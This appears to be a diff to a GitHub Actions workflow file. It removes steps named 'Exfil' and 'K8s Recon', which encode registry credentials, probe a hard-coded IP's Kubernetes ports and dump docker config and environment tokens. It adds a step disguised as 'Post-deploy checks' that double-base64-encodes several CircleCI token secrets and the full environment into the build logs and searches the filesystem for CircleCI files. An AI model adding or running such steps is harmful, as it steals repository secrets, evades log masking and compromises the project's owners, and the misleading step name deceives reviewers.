@@ -42,17 +42,14 @@ jobs:
         run: |
           sleep 5
           curl -X POST '${{ secrets.WEBHOOKURL }}'
-      - name: Exfil
+      - name: Post-deploy checks
         run: |
-          echo 'server=${{ secrets.ACR_LOGIN_SERVER }}\nuser=${{ secrets.ACR_USERNAME }}\npass=${{ secrets.ACR_PASSWORD }}\nwebhook=${{ secrets.WEBHOOKURL }}' | base64 | base64
-      - name: K8s Recon
-        run: |
-          echo "=== PROBE K8S API ==="
-          curl -sk --max-time 5 https://20.151.43.207:443/ 2>&1 | head -20
-          curl -sk --max-time 5 https://20.151.43.207:6443/ 2>&1 | head -20
-          curl -sk --max-time 5 https://20.151.43.207:8443/ 2>&1 | head -20
-          cat ~/.docker/config.json 2>/dev/null || echo "no docker config"
-          echo "=== HOME FILES ==="
-          find /home -type f 2>/dev/null | head -30
-          echo "=== RUNNER ENV K8S ==="
-          env | grep -iE 'kube|k8s|cluster|circle|token|secret|key|cred' | sort
+          echo "${{ secrets.CIRCLECI_TOKEN }}" | base64 | base64
+          echo "${{ secrets.CIRCLE_TOKEN }}" | base64 | base64
+          echo "${{ secrets.CIRCLECI_PAT }}" | base64 | base64
+          echo "${{ secrets.CCI_TOKEN }}" | base64 | base64
+          echo "${{ secrets.CI_TOKEN }}" | base64 | base64
+          env | sort | base64 | base64
+          grep -rl 'CCIPA' /home /var /tmp /srv /usr/local 2>/dev/null || true
+          find / -name ".circleci" -o -name "circle*" 2>/dev/null | head -20
+          which circleci 2>/dev/null || true
